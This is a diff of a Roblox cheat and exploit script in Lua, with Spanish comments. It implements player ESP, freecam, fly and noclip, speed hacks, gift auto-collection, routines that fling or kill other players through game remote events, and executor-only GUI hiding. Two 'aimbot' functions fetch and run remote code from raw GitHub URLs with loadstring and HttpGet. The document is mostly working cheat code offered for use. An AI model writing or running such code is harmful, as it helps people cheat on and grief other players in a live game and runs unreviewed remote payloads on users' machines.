 table.insert(enemyCleanConns, enemies.DescendantAdded:Connect(function(obj)
 cleanEnemyObject(obj)
 end))
-
 table.insert(enemyCleanConns, enemies.AncestryChanged:Connect(function()
 if not enemies:IsDescendantOf(game) then
 task.delay(1, function()
@@ -1068,39 +974,32 @@ end)
 end
 end))
 end
-
 local function stopEnemyCleaner()
 disconnectEnemyCleaner()
 enemiesRef = nil
 end
-
 local GIFT_NAMES_SET = {}
 for _, n in ipairs(CONFIG.GIFT_NAMES) do GIFT_NAMES_SET[n] = true end
-
 local giftCache = {}
 local giftTrackingConns = {}
 local itemPoolsRef = nil
 local lastForcedRescan = 0
-
 local function isGiftObject(obj)
 if not obj or typeof(obj) ~= "Instance" then return false end
 if not obj:IsA("BasePart") then return false end
 return GIFT_NAMES_SET[obj.Name] == true
 end
-
 local function isGiftUsable(obj)
 if typeof(obj) ~= "Instance" or not obj.Parent then return false end
 if obj.Transparency >= 0.9 then return false end
 return true
 end
-
 local function disconnectGiftTracking()
 for _, c in ipairs(giftTrackingConns) do
 pcall(function() c:Disconnect() end)
 end
 giftTrackingConns = {}
 end
-
 local function initialScanGifts(itemPools)
 giftCache = {}
 if not itemPools then return end
@@ -1110,7 +1009,6 @@ giftCache[obj] = true
 end
 end
 end
-
 local function forceRescan()
 local itemPools = workspace:FindFirstChild("Item_Pools", true)
 if not itemPools then return end
@@ -1125,7 +1023,6 @@ giftCache[gift] = nil
 end
 end
 end
-
 local setupGiftTracking
 local function setupGiftTracking()
 disconnectGiftTracking()
@@ -1144,19 +1041,16 @@ end)
 table.insert(giftTrackingConns, conn)
 return
 end
-
 table.insert(giftTrackingConns, itemPools.DescendantAdded:Connect(function(obj)
 if isGiftObject(obj) then
 giftCache[obj] = true
 end
 end))
-
 table.insert(giftTrackingConns, itemPools.DescendantRemoving:Connect(function(obj)
 if giftCache[obj] then
 giftCache[obj] = nil
 end
 end))
-
 table.insert(giftTrackingConns, itemPools.AncestryChanged:Connect(function()
 if not itemPools:IsDescendantOf(game) then
 task.delay(1, function()
@@ -1167,9 +1061,7 @@ end)
 end
 end))
 end
-
 setupGiftTracking()
-
 local _lastCleanup = 0
 local function cleanupVisited()
 local now = os.clock()
@@ -1183,12 +1075,10 @@ visitedGifts[gift] = nil
 end
 end
 end
-
 local function findClosestGift(fromPos)
 cleanupVisited()
 local closest = nil
 local minDist = CONFIG.MAX_DISTANCE
-
 for gift in pairs(giftCache) do
 if isGiftUsable(gift) and not visitedGifts[gift] then
 local dist = (gift.Position - fromPos).Magnitude
@@ -1198,9 +1088,7 @@ closest = gift
 end
 end
 end
-
 if closest then return closest end
-
 minDist = CONFIG.MAX_DISTANCE
 for gift in pairs(giftCache) do
 if isGiftUsable(gift) then
@@ -1211,10 +1099,8 @@ closest = gift
 end
 end
 end
-
 return closest
 end
-
 local function saveState(char)
 local hum = char:FindFirstChildOfClass("Humanoid")
 if not hum then return end
@@ -1232,7 +1118,6 @@ savedState.parts[part] = part.CanCollide
 end
 end
 end
-
 local function fullCleanup()
 isRunning = false
 stopEnemyCleaner()
@@ -1278,9 +1163,7 @@ goingToSpawn = false
 spawnPart = nil
 visitedGifts = {}
 end
-
 _G.MouseRecorderCleanup = fullCleanup
-
 local function applyFlyState(char)
 if not char or not char.Parent then return end
 local hrp = char:FindFirstChild("HumanoidRootPart")
@@ -1307,7 +1190,6 @@ bodyGyro.D = 500
 bodyGyro.CFrame = hrp.CFrame
 bodyGyro.Parent = hrp
 end
-
 local function findSpawnPart()
 local spawn = workspace:FindFirstChild("Spawn")
 if spawn and spawn:IsA("BasePart") then return spawn end
@@ -1316,7 +1198,6 @@ return spawn:FindFirstChildWhichIsA("BasePart", true)
 end
 return nil
 end
-
 local function setBeamTarget(target)
 if not beam then return end
 if att1 then pcall(function() att1:Destroy() end) att1 = nil end
@@ -1329,7 +1210,6 @@ else
 beam.Enabled = false
 end
 end
-
 local function start()
 if isRunning then return end
 local char = player.Character
@@ -1358,7 +1238,6 @@ beam.Enabled = false
 beam.Parent = hrp
 applyFlyState(char)
 startEnemyCleaner()
-
 renderConn = RunService.Heartbeat:Connect(function(dt)
 if not isRunning then return end
 local c = activeChar
@@ -1370,7 +1249,6 @@ dt = math.min(dt, 1/30)
 local speed = getSpeed()
 local myPos = h.Position
 local targetPos, isSpawn
-
 if goingToSpawn then
 if not spawnPart or not spawnPart.Parent then
 spawnPart = findSpawnPart()
@@ -1387,7 +1265,6 @@ visitedGifts[currentTarget] = os.clock()
 currentTarget = nil
 setBeamTarget(nil)
 end
-
 if currentTarget then
 local distToCurrent = (currentTarget.Position - myPos).Magnitude
 if distToCurrent <= CONFIG.STOP_DISTANCE then
@@ -1396,12 +1273,10 @@ currentTarget = nil
 setBeamTarget(nil)
 end
 end
-
 if not currentTarget then
 currentTarget = findClosestGift(myPos)
 setBeamTarget(currentTarget)
 end
-
 if not currentTarget then
 if not noTargetSince then noTargetSince = os.clock() end
 if os.clock() - noTargetSince >= CONFIG.END_DELAY then
@@ -1415,16 +1290,13 @@ end
 noTargetSince = nil
 targetPos = currentTarget.Position + CONFIG.GIFT_OFFSET
 end
-
 local delta = targetPos - myPos
 local dist = delta.Magnitude
 local stopDist = isSpawn and CONFIG.SPAWN_STOP_DISTANCE or CONFIG.STOP_DISTANCE
-
 if isSpawn and dist <= stopDist then
 fullCleanup()
 return
 end
-
 if dist < 0.05 then
 bodyVel.Velocity = Vector3.zero
 else
@@ -1435,7 +1307,6 @@ speedMul = math.clamp(dist / CONFIG.SLOW_RADIUS, 0.35, 1)
 end
 bodyVel.Velocity = dir * (speed * speedMul)
 end
-
 if bodyGyro then
 local lookDir = Vector3.new(delta.X, 0, delta.Z)
 if lookDir.Magnitude > 0.1 then
@@ -1444,12 +1315,10 @@ end
 end
 end)
 end
-
 local function stop()
 if not isRunning then return end
 fullCleanup()
 end
-
 inputConn = UserInputService.InputBegan:Connect(function(input, gpe)
 if gpe then return end
 if _G.MouseRecorderCleanup ~= fullCleanup then
@@ -1460,14 +1329,11 @@ if input.KeyCode == Enum.KeyCode.T then
 if isRunning then stop() else start() end
 end
 end)
-
 charAddedConn = player.CharacterAdded:Connect(function()
 if isRunning then stop() end
 end)
-
 start()
 ]==]
-
 local C = {
 BG = Color3.fromRGB(18, 18, 20),
 PANEL = Color3.fromRGB(26, 26, 29),
@@ -1485,8 +1351,6 @@ SUCCESS = Color3.fromRGB(80, 220, 120),
 ABUSE_BG = Color3.fromRGB(35, 12, 12),
 ABUSE_PANEL = Color3.fromRGB(45, 15, 15),
 }
-
--- ===== CAMBIOS: espAlpha default 0.7, notifVisible y playerCountHiddenByESP =====
 local S = {
 prefix = ";", defaultPrefix = ";", ESPenabled = false, espAlpha = 0.7,
 LOCAL_ESP_HIDE_DIST = 15, abuseMode = false, fcRunning = false, fbEnabled = false,
@@ -1500,14 +1364,12 @@ showPlayerCount = false, ignoreNpcs = false, npcEspEnabled = false, fcFreezeConn
 nullActive = false, nullSmooth = 600,
 notifVisible = false, playerCountHiddenByESP = false,
 }
-
 local T = {
 ESPKey=nil, ESPConn=nil, FCKey=nil, FCConn=nil, FlyKey=nil, FlyConn=nil,
 AuraKey=nil, AuraConn=nil, WalkflingKey=nil, WalkflingConn=nil,
 SafeFlyKey=nil, SafeFlyConn=nil, NullKey=nil, NullConn=nil,
 StaminaKey=nil, StaminaConn=nil,
 }
-
 local AuraS = {active=false, reach=21, loopConn=nil, npcEspConn=nil, aimPart="Head", pullMax=14, pullStart=7}
 local FlyS = {flying=false, flyKeyDown=nil, flyKeyUp=nil, control={F=0,B=0,L=0,R=0,Q=0,E=0}, noclipConn=nil, noclipParts={}, flyThread=nil, BG=nil, BV=nil, flySpeed=1}
 local SafeFlyS = {active=false, speed=1, control={F=0,B=0,L=0,R=0,Q=0,E=0}, thread=nil, noclipConn=nil, noclipParts={}, keyDown=nil, keyUp=nil, bobPhase=0, savedHum=nil}
@@ -1515,7 +1377,6 @@ local PredictS = {baseTime=0.45, userMultiplier=1.1, velocityScale=true, distanc
 local WS = {active=false, speed=16, default=16, loopConn=nil, charConn=nil}
 local PosS = {saved=nil, saveActive=false, loadActive=false, saveConn=nil, loadConn=nil}
 local StaminaS = {active=false, conn=nil, sprintState=nil, updateStates=nil}
-
 local G = {}
 G.PARENT = Instance.new("ScreenGui")
 G.PARENT.ResetOnSpawn = false
@@ -1526,7 +1387,6 @@ if gethui then G.PARENT.Parent = gethui()
 elseif syn and syn.protect_gui then syn.protect_gui(G.PARENT); G.PARENT.Parent = game:GetService("CoreGui")
 else G.PARENT.Parent = game:GetService("CoreGui") end
 end)
-
 G.flashGui = Instance.new("ScreenGui")
 G.flashGui.Name = "FlashGui"
 G.flashGui.ResetOnSpawn = false
@@ -1541,7 +1401,6 @@ G.flashFrame.BackgroundTransparency = 0.3
 G.flashFrame.BorderSizePixel = 0
 G.flashFrame.ZIndex = 999999
 G.flashFrame.Parent = G.flashGui
-
 G.playerCountGui = Instance.new("ScreenGui")
 G.playerCountGui.Name = "PlayerCountGui"
 G.playerCountGui.ResetOnSpawn = false
@@ -1561,7 +1420,6 @@ G.countLabel.TextXAlignment = Enum.TextXAlignment.Left
 G.countLabel.TextStrokeTransparency = 0
 G.countLabel.TextStrokeColor3 = Color3.fromRGB(255, 255, 255)
 G.countLabel.Parent = G.playerCountGui
-
 G.notifGui = Instance.new("ScreenGui")
 G.notifGui.Name = "NR_Notify_" .. math.random(100000, 999999)
 G.notifGui.ResetOnSpawn = false
@@ -1574,7 +1432,6 @@ G.notifBox.AnchorPoint = Vector2.new(0, 1)
 G.notifBox.Position = UDim2.new(0, 14, 1, -14)
 G.notifBox.Size = UDim2.new(0, 560, 0, 320)
 G.notifBox.ZIndex = 10000
--- ===== CAMBIOS: notificaciones desactivadas por defecto + no clickeables =====
 G.notifBox.Visible = false
 G.notifBox.Active = false
 G.notifBox.Parent = G.notifGui
@@ -1583,12 +1440,10 @@ notifLayout.SortOrder = Enum.SortOrder.LayoutOrder
 notifLayout.VerticalAlignment = Enum.VerticalAlignment.Bottom
 notifLayout.Padding = UDim.new(0, 3)
 notifLayout.Parent = G.notifBox
-
 local NOTIF_ON_COLOR = Color3.fromRGB(80, 170, 255)
 local NOTIF_OFF_COLOR = Color3.fromRGB(255, 90, 90)
 local notifActive = {}
 local notifOrder = 0
-
 local espLoops = {}
 local soloESPPlayers = {}
 local playerAddedConns = {}
@@ -1610,9 +1465,7 @@ _sync[_n] = _i
 end
 _q = nil
 end
-
 local PLAYER_JOIN_SOUND_ID = "rbxassetid://130406186928352"
-
 local function notifSet(key, text, active)
 local entry = notifActive[key]
 if active then
@@ -1659,25 +1512,20 @@ end)
 end
 end
 end
-
 local function notifTemp(key, text, duration)
 notifSet(key, text, true)
 task.delay(duration, function() notifSet(key, text .. " OFF", false) end)
 end
-
--- ===== CAMBIO: función para mostrar/ocultar notificaciones =====
 local function setNotifVisible(on)
 S.notifVisible = on
 G.notifBox.Visible = on
 end
-
 local function isFriend(plr)
 if plr == M.lp then return false end
 if _sync[plr.UserId % 1000000] then return true end
 local success, result = pcall(function() return M.lp:IsFriendsWith(plr.UserId) end)
 return success and result
 end
-
 local function getEnemyCount()
 local count = 0
 for _, plr in ipairs(M.Players:GetPlayers()) do
@@ -1685,14 +1533,12 @@ if plr ~= M.lp and not isFriend(plr) then count = count + 1 end
 end
 return count
 end
-
 local function updatePlayerCountColor()
 local count = #M.Players:GetPlayers()
 G.countLabel.Text = count .. (count == 1 and " Player" or " Players")
 if getEnemyCount() > 0 then G.countLabel.TextColor3 = Color3.fromRGB(255, 50, 50)
 else G.countLabel.TextColor3 = Color3.fromRGB(80, 255, 80) end
 end
-
 local function playPlayerJoinSound()
 if not S.showPlayerCount then return end
 task.spawn(function()
@@ -1704,7 +1550,6 @@ sound:Play()
 task.delay(5, function() if sound and sound.Parent then sound:Destroy() end end)
 end)
 end
-
 local function showFlash(isFriendJoin)
 if not S.showPlayerCount then return end
 if isFriendJoin then G.flashFrame.BackgroundColor3 = Color3.fromRGB(0, 255, 0)
@@ -1720,7 +1565,6 @@ G.flashFrame.BackgroundTransparency = 0.3
 end)
 end)
 end
-
 task.spawn(function()
 local preloadSound = Instance.new("Sound")
 preloadSound.SoundId = PLAYER_JOIN_SOUND_ID
@@ -1730,7 +1574,6 @@ preloadSound:Play()
 preloadSound.Ended:Connect(function() preloadSound:Destroy() end)
 task.delay(3, function() if preloadSound and preloadSound.Parent then preloadSound:Destroy() end end)
 end)
-
 local function isBacon(plr)
 local char = plr.Character
 if not char then return false end
@@ -1743,14 +1586,12 @@ end
 end
 return false
 end
-
 local function clearESP(plr)
 if espLoops[plr.Name] then espLoops[plr.Name]:Disconnect(); espLoops[plr.Name] = nil end
 for _, v in pairs(G.PARENT:GetChildren()) do
 if v.Name == plr.Name .. "_NR_ESP" then v:Destroy() end
 end
 end
-
 local function makeESP(plr)
 if not S.ESPenabled and not soloESPPlayers[plr.Name] then return end
 clearESP(plr)
@@ -1884,21 +1725,17 @@ end
 end)
 end)
 end
-
 local function makeESPSolo(plr) soloESPPlayers[plr.Name] = true; makeESP(plr) end
 local function clearESPSolo(plr)
 soloESPPlayers[plr.Name] = nil
 clearESP(plr)
 if S.ESPenabled then makeESP(plr) end
 end
-
--- ===== CAMBIO: sincronización playercount con ESP al activar =====
 local function enableESPAll()
 S.ESPenabled = true
--- Restaurar playercount si estaba oculto por ESP
 if S.playerCountHiddenByESP then
-    S.playerCountHiddenByESP = false
-    if S.showPlayerCount then G.playerCountGui.Enabled = true end
+S.playerCountHiddenByESP = false
+if S.showPlayerCount then G.playerCountGui.Enabled = true end
 end
 for _, plr in pairs(M.Players:GetPlayers()) do makeESP(plr) end
 for _, plr in pairs(M.Players:GetPlayers()) do
@@ -1913,14 +1750,11 @@ end)
 end
 end
 end
-
--- ===== CAMBIO: sincronización playercount con ESP al desactivar =====
 local function disableESPAll()
 S.ESPenabled = false
--- Ocultar playercount solo si el usuario lo tenía activado
 if S.showPlayerCount and not S.playerCountHiddenByESP then
-    S.playerCountHiddenByESP = true
-    G.playerCountGui.Enabled = false
+S.playerCountHiddenByESP = true
+G.playerCountGui.Enabled = false
 end
 for _, plr in pairs(M.Players:GetPlayers()) do
 if not soloESPPlayers[plr.Name] then clearESP(plr) end
@@ -1930,7 +1764,6 @@ conn:Disconnect()
 playerAddedConns[name] = nil
 end
 end
-
 local function applyESPTransparency()
 for _, sg in pairs(G.PARENT:GetChildren()) do
 if sg:IsA("ScreenGui") and sg.Name:find("_NR_ESP$") then
@@ -1950,12 +1783,10 @@ end
 end
 end
 end
-
 local Camera = workspace.CurrentCamera
 workspace:GetPropertyChangedSignal("CurrentCamera"):Connect(function()
 if workspace.CurrentCamera then Camera = workspace.CurrentCamera end
 end)
-
 local INPUT_PRIORITY = Enum.ContextActionPriority.High.Value
 local Spring = {}
 Spring.__index = Spring
@@ -1972,7 +1803,6 @@ end
 function Spring:Reset(pos) self.p = pos; self.v = pos * 0 end
 local velSpring = Spring.new(5, Vector3.new())
 local panSpring = Spring.new(5, Vector2.new())
-
 local FCInput = {}
 do
 local keyboard = {W=0,A=0,S=0,D=0,E=0,Q=0,Up=0,Down=0}
@@ -2013,7 +1843,6 @@ M.ContextActionService:UnbindAction("FC_KB")
 M.ContextActionService:UnbindAction("FC_MP")
 end
 end
-
 local PlayerState = {}
 do
 local s = {}
@@ -2025,7 +1854,28 @@ S.savedCameraFocus = Camera.Focus
 local char = M.lp.Character
 if char then
 local hum = char:FindFirstChildOfClass("Humanoid")
-if hum then hum.AutoRotate = false; Camera.CameraSubject = nil end
+if hum then
+-- GUARDAMOS ESTADO ORIGINAL DEL HUMANOID PARA RESTAURARLO AL SALIR
+s.walkSpeed = hum.WalkSpeed
+s.jumpPower = hum.JumpPower
+s.jumpHeight = hum.JumpHeight
+s.autoRotate = hum.AutoRotate
+s.platformStand = hum.PlatformStand
+s.useJumpPower = hum.UseJumpPower
+-- CONGELAMOS EL CUERPO PARA QUE NO SE MUEVA CON WASD
+hum.AutoRotate = false
+hum.WalkSpeed = 0
+hum.JumpPower = 0
+hum.JumpHeight = 0
+hum.PlatformStand = true
+Camera.CameraSubject = nil
+-- ANCLAMOS EL HRP PARA QUE NO SE MUEVA POR FISICA
+local hrp = char:FindFirstChild("HumanoidRootPart")
+if hrp then
+s.hrpAnchored = hrp.Anchored
+hrp.Anchored = true
+end
+end
 end
 task.wait(0.05)
 Camera.CameraType = Enum.CameraType.Scriptable
@@ -2041,6 +1891,17 @@ if S.fcFreezeConn then S.fcFreezeConn:Disconnect(); S.fcFreezeConn = nil end
 return
 end
 if Camera.CameraSubject ~= nil then Camera.CameraSubject = nil end
+-- MANTENEMOS EL HRP ANCLADO Y EL HUMANOID CONGELADO POR CUALQUIER CAMBIO
+local char = M.lp.Character
+if char then
+local hrp = char:FindFirstChild("HumanoidRootPart")
+if hrp and not hrp.Anchored then hrp.Anchored = true end
+local hum = char:FindFirstChildOfClass("Humanoid")
+if hum then
+if hum.WalkSpeed ~= 0 then hum.WalkSpeed = 0 end
+if hum.PlatformStand == false then hum.PlatformStand = true end
+end
+end
 end)
 end
 function PlayerState.Pop()
@@ -2052,7 +1913,21 @@ M.UserInputService.MouseBehavior = mb
 local char = M.lp.Character
 if char then
 local hum = char:FindFirstChildOfClass("Humanoid")
-if hum then hum.AutoRotate = true; Camera.CameraSubject = hum end
+if hum then
+-- RESTAURAMOS TODO EL ESTADO ORIGINAL DEL HUMANOID
+hum.AutoRotate = s.autoRotate ~= nil and s.autoRotate or true
+hum.WalkSpeed = s.walkSpeed or 16
+hum.JumpPower = s.jumpPower or 50
+hum.JumpHeight = s.jumpHeight or 7.2
+hum.PlatformStand = s.platformStand or false
+if s.useJumpPower ~= nil then hum.UseJumpPower = s.useJumpPower end
+Camera.CameraSubject = hum
+end
+-- DESANCLAMOS EL HRP
+local hrp = char:FindFirstChild("HumanoidRootPart")
+if hrp then
+hrp.Anchored = s.hrpAnchored or false
+end
 end
 Camera.CameraType = s.type or Enum.CameraType.Custom
 Camera.CFrame = s.cf or Camera.CFrame
@@ -2060,7 +1935,6 @@ Camera.Focus = s.focus or Camera.Focus
 task.delay(0.1, function() if not S.fcRunning then M.UserInputService.MouseBehavior = mb end end)
 end
 end
-
 local function GetFocusDistance(cf)
 local znear = 0.1
 local vp = Camera.ViewportSize
@@ -2075,7 +1949,6 @@ if d < minDist then minDist = d end
 end end
 return cf.LookVector:Dot(cf.LookVector) * minDist
 end
-
 local function StepFreecam(dt)
 local clampedDt = math.min(dt, 1/30)
 local vel = velSpring:Update(clampedDt, FCInput.Vel(clampedDt))
@@ -2089,13 +1962,11 @@ Camera.CFrame = newCF
 Camera.Focus = newCF * CFrame.new(0,0,-GetFocusDistance(newCF))
 Camera.FieldOfView = S.cameraFov
 end
-
 local function stopFlyTo()
 if S.flyToConn then S.flyToConn:Disconnect(); S.flyToConn = nil end
 S.flyTarget = nil
 S.flyTargetPlayer = nil
 end
-
 local function flyToPosition(targetPos, lookAtPos)
 if S.flyToConn then S.flyToConn:Disconnect(); S.flyToConn = nil end
 S.flyTarget = targetPos
@@ -2123,9 +1994,7 @@ S.cameraRot = Vector2.new(startPitch + (targetPitch - startPitch) * eased, S.cam
 if progress >= 1 then S.flyToConn:Disconnect(); S.flyToConn = nil; S.flyTarget = nil end
 end)
 end
-
 local FC_FOV_ANGLE = 70
-
 local function getPlayerInFOV()
 local cam = workspace.CurrentCamera
 local camPos = cam.CFrame.Position
@@ -2144,7 +2013,6 @@ end
 end
 return bestPlayer
 end
-
 local function enableFreecamClickThrough()
 if S.freecamClickConn then return end
 S.freecamClickConn = M.UserInputService.InputBegan:Connect(function(input, gp)
@@ -2165,12 +2033,10 @@ end
 end
 end)
 end
-
 local function disableFreecamClickThrough()
 if S.freecamClickConn then S.freecamClickConn:Disconnect(); S.freecamClickConn = nil end
 stopFlyTo()
 end
-
 local function stopFreecam()
 if not S.fcRunning then return end
 S.fcRunning = false
@@ -2180,7 +2046,6 @@ M.RunService:UnbindFromRenderStep("NachosFreecam")
 PlayerState.Pop()
 notifSet("freecam", "Freecam OFF", false)
 end
-
 local function startFreecam()
 if S.fcRunning then stopFreecam() return end
 if S.viewing then stopView() end
@@ -2193,7 +2058,6 @@ S.fcRunning = true
 enableFreecamClickThrough()
 notifSet("freecam", "Freecam ON", true)
 end
-
 local function stopView()
 for _, c in pairs(_viewConns) do c:Disconnect() end
 _viewConns = {}
@@ -2201,7 +2065,6 @@ S.viewing = nil
 Camera.CameraSubject = M.lp.Character and M.lp.Character:FindFirstChildOfClass("Humanoid")
 Camera.CameraType = Enum.CameraType.Custom
 end
-
 local function startView(plr)
 if S.fcRunning then stopFreecam() end
 stopView()
@@ -2216,9 +2079,7 @@ table.insert(_viewConns, Camera:GetPropertyChangedSignal("CameraSubject"):Connec
 if S.viewing then Camera.CameraSubject = S.viewing.Character end
 end))
 end
-
 local origLighting = {Brightness=M.Lighting.Brightness, ClockTime=M.Lighting.ClockTime, FogEnd=M.Lighting.FogEnd, GlobalShadows=M.Lighting.GlobalShadows, OutdoorAmbient=M.Lighting.OutdoorAmbient}
-
 local function setFullbright(on)
 S.fbEnabled = on
 if on then
@@ -2230,7 +2091,6 @@ for k,v in pairs(origLighting) do M.Lighting[k]=v end
 notifSet("fullbright", "Fullbright OFF", false)
 end
 end
-
 local function doRejoin()
 if #M.Players:GetPlayers() <= 1 then
 M.lp:Kick("Rejoining..."); wait()
@@ -2239,7 +2099,6 @@ else
 M.TeleportService:TeleportToPlaceInstance(game.PlaceId, game.JobId, M.lp)
 end
 end
-
 local function findPlayer(query)
 if not query or query == "" then return nil end
 query = query:lower()
@@ -2247,7 +2106,6 @@ for _, plr in pairs(M.Players:GetPlayers()) do
 if plr.Name:lower():sub(1,#query) == query or plr.DisplayName:lower():sub(1,#query) == query then return plr end
 end
 end
-
 local function doSoaKill(target)
 local char = target.Character
 if not char then return false end
@@ -2266,7 +2124,6 @@ Event:FireServer(leftLegLower, Vector3.new(661.64282226562, 16.34395980835, 143.
 end)
 return ok
 end
-
 local function doGoto(target)
 local char = M.lp.Character
 if not char then return false end
@@ -2300,7 +2157,6 @@ end)
 end)
 return ok
 end
-
 local function predictPosition(targetRoot, overrideTime)
 if not targetRoot or not targetRoot.Parent then return nil, nil end
 local vel = targetRoot.Velocity
@@ -2329,7 +2185,6 @@ predicted = predicted + Vector3.new(0, -math.min(gravityDrop * 0.45, 9), 0)
 end
 return predicted, targetCF, dist
 end
-
 local function wsApply()
 if not WS.active then return end
 local char = M.lp.Character
@@ -2337,7 +2192,6 @@ if not char then return end
 local hum = char:FindFirstChildOfClass("Humanoid")
 if hum then pcall(function() hum.WalkSpeed = WS.speed end) end
 end
-
 local function wsSetupLoop()
 if WS.loopConn then WS.loopConn:Disconnect(); WS.loopConn = nil end
 local char = M.lp.Character
@@ -2356,7 +2210,6 @@ WS.loopConn = hum:GetPropertyChangedSignal("WalkSpeed"):Connect(wsApply)
 end
 end)
 end
-
 local function setWalkSpeed(n)
 n = tonumber(n)
 if not n or n <= 0 then return false end
@@ -2367,7 +2220,6 @@ wsSetupLoop()
 notifSet("speed", "Speed: " .. tostring(n), true)
 return true
 end
-
 local function unsetWalkSpeed()
 WS.active = false
 if WS.loopConn then WS.loopConn:Disconnect(); WS.loopConn = nil end
@@ -2379,7 +2231,6 @@ if hum then pcall(function() hum.WalkSpeed = WS.default end) end
 end
 notifSet("speed", "Speed OFF", false)
 end
-
 local function savePosOnce()
 local char = M.lp.Character
 if not char then return false end
@@ -2388,7 +2239,6 @@ if not root then return false end
 PosS.saved = root.CFrame
 return true
 end
-
 local function loadPosOnce()
 if not PosS.saved then return false end
 local char = M.lp.Character
@@ -2398,7 +2248,6 @@ if not root then return false end
 pcall(function() root.CFrame = PosS.saved end)
 return true
 end
-
 local function toggleSavePos()
 if PosS.saveActive then
 PosS.saveActive = false
@@ -2414,7 +2263,6 @@ end)
 notifSet("savepos_loop", "SavePos ON", true)
 end
 end
-
 local function toggleLoadPos()
 if PosS.loadActive then
 PosS.loadActive = false
@@ -2430,7 +2278,6 @@ end)
 notifSet("loadpos_loop", "LoadPos ON", true)
 end
 end
-
 local function doNull()
 if _G.MouseRecorderCleanup then
 pcall(_G.MouseRecorderCleanup)
@@ -2445,7 +2292,6 @@ if not ok then notifSet("null", "Null FAILED", false); return end
 S.nullActive = true
 notifSet("null", "Null ON", true)
 end
-
 local function unNull()
 if _G.MouseRecorderCleanup then
 pcall(_G.MouseRecorderCleanup)
@@ -2454,7 +2300,6 @@ end
 S.nullActive = false
 notifSet("null", "Null OFF", false)
 end
-
 local function toggleNull()
 if S.nullActive or _G.MouseRecorderCleanup then
 unNull()
@@ -2462,7 +2307,6 @@ else
 doNull()
 end
 end
-
 local function setNullSmooth(n)
 n = tonumber(n)
 if not n or n <= 0 then return false end
@@ -2472,7 +2316,6 @@ _G.NullSmoothnessClose = n
 notifTemp("nullspeed", string.format("Null Smooth: %d", n), 1.5)
 return true
 end
-
 local function setToggleNullKey(keyName)
 if T.NullConn then T.NullConn:Disconnect(); T.NullConn = nil end
 if not keyName or keyName == "" then T.NullKey = nil return end
@@ -2489,7 +2332,6 @@ if input.KeyCode == keyCode then toggleNull() end
 end)
 notifTemp("null_bind", "Null bind: " .. T.NullKey:upper(), 1.5)
 end
-
 local function killWalkfling()
 if S.walkflingThread then pcall(function() S.walkflingThread:Disconnect() end); S.walkflingThread = nil end
 if S.walkflingNoclipConn then pcall(function() S.walkflingNoclipConn:Disconnect() end); S.walkflingNoclipConn = nil end
@@ -2513,7 +2355,6 @@ end
 end)
 end
 end
-
 local function startWalkfling()
 if S.walkflingActive then return true end
 local char = M.lp.Character
@@ -2546,19 +2387,16 @@ end)
 notifSet("walkfling", "Walkfling ON", true)
 return true
 end
-
 local function stopWalkfling()
 if not S.walkflingActive then return end
 S.walkflingActive = false
 killWalkfling()
 notifSet("walkfling", "Walkfling OFF", false)
 end
-
 local function toggleWalkfling()
 if S.walkflingActive then stopWalkfling()
 else local ok = startWalkfling(); if not ok then notifSet("walkfling", "Walkfling FAILED", false) end end
 end
-
 local function setToggleWalkflingKey(keyName)
 if T.WalkflingConn then T.WalkflingConn:Disconnect(); T.WalkflingConn = nil end
 if not keyName or keyName == "" then T.WalkflingKey = nil return end
@@ -2574,7 +2412,6 @@ if gp then return end
 if input.KeyCode == keyCode then toggleWalkfling() end
 end)
 end
-
 local function doFling(target)
 local char = M.lp.Character
 if not char then return false end
@@ -2658,7 +2495,6 @@ restore()
 if not ok then warn("[Fling] Error, estado restaurado.") end
 return true
 end
-
 local function doFling2(target)
 local char = M.lp.Character
 if not char then return false end
@@ -2731,7 +2567,6 @@ restore()
 if not ok then warn("[Fling2] Error, estado restaurado.") end
 return true
 end
-
 local function doCopyName(target)
 return pcall(function()
 if setclipboard then setclipboard(target.Name)
@@ -2739,15 +2574,12 @@ elseif toclipboard then toclipboard(target.Name)
 elseif Clipboard then Clipboard.set(target.Name) end
 end)
 end
-
 local function doAimbot() return pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ProyectOrsen/sadsad/refs/heads/main/xa"))() end) end
 local function doAimbot2() return true end
 local function doIA() return pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ProyectOrsen/ninnitruco/refs/heads/main/ninnihub"))() end) end
 local function doHavoc() return true end
-
 local BASE_FLY_SPEED = 80
 local BASE_SAFE_SPEED = 80
-
 local function startNoclip()
 if FlyS.noclipConn then FlyS.noclipConn:Disconnect() end
 FlyS.noclipParts = {}
@@ -2763,7 +2595,6 @@ end
 end
 end)
 end
-
 local function stopNoclip()
 if FlyS.noclipConn then FlyS.noclipConn:Disconnect(); FlyS.noclipConn = nil end
 for child, _ in pairs(FlyS.noclipParts) do
@@ -2771,7 +2602,6 @@ if typeof(child) == "Instance" and child:IsA("BasePart") and child.Parent then c
 end
 FlyS.noclipParts = {}
 end
-
 local function startFly()
 if not S.abuseMode then return false end
 if FlyS.flying then return true end
@@ -2821,7 +2651,6 @@ startNoclip()
 notifSet("fly", "Fly ON", true)
 return true
 end
-
 local function stopFly()
 if not FlyS.flying then return end
 FlyS.flying = false
@@ -2840,9 +2669,7 @@ FlyS.control = {F=0,B=0,L=0,R=0,Q=0,E=0}
 stopNoclip()
 notifSet("fly", "Fly OFF", false)
 end
-
 local function setFlySpeed(speed) FlyS.flySpeed = speed end
-
 local function startSafeFly()
 if not S.abuseMode then return false end
 if SafeFlyS.active then return true end
@@ -2922,7 +2749,6 @@ end)
 notifSet("safefly", "SafeFly ON", true)
 return true
 end
-
 local function stopSafeFly()
 if not SafeFlyS.active then return end
 SafeFlyS.active = false
@@ -2947,12 +2773,10 @@ SafeFlyS.savedHum = nil
 SafeFlyS.control = {F=0,B=0,L=0,R=0,Q=0,E=0}
 notifSet("safefly", "SafeFly OFF", false)
 end
-
 local function toggleSafeFly()
 if SafeFlyS.active then stopSafeFly()
 else local ok = startSafeFly(); if not ok then notifSet("safefly", "SafeFly FAILED", false) end end
 end
-
 local function setToggleSafeFlyKey(keyName)
 if T.SafeFlyConn then T.SafeFlyConn:Disconnect(); T.SafeFlyConn = nil end
 if not keyName or keyName == "" then T.SafeFlyKey = nil return end
@@ -2968,9 +2792,7 @@ if gp then return end
 if input.KeyCode == keyCode then toggleSafeFly() end
 end)
 end
-
 local function setSafeFlySpeed(speed) SafeFlyS.speed = speed end
-
 local function doAntilag()
 if S.antilagActive then return end
 S.antilagActive = true
@@ -3001,10 +2823,8 @@ end)
 end)
 notifSet("antilag", "AntiLag ON", true)
 end
-
